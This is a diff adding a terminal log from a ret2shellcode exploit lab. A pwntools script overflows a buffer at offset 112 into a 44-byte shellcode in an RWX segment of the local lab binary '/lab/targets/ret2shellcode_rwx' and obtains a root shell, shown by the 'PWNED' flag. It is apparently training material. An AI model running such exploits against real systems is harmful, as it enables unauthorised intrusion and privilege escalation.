@@ -1,0 +1,18 @@
+$ cd basic/ret2shellcode && AUTO=1 python3 exploit.py
+# returncode=0
+
+[*] buf2 所在 PT_LOAD p_flags=0x7（含 PF_X，RWX 已就绪）
+[*] shellcode 长度 = 44
+[*] buf2 = 0x804a080, 覆盖偏移 = 112
+[x] Starting local process '/lab/targets/ret2shellcode_rwx'
+[+] Starting local process '/lab/targets/ret2shellcode_rwx': pid 223
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 9B
+[x] Receiving all data: 48B
+[x] Receiving all data: 68B
+[*] Process '/lab/targets/ret2shellcode_rwx' stopped with exit code 0 (pid 223)
+[+] Receiving all data: Done (68B)
+bye bye ~uid=0(root) gid=0(root) groups=0(root)
+PWNED_ret2shellcode
+
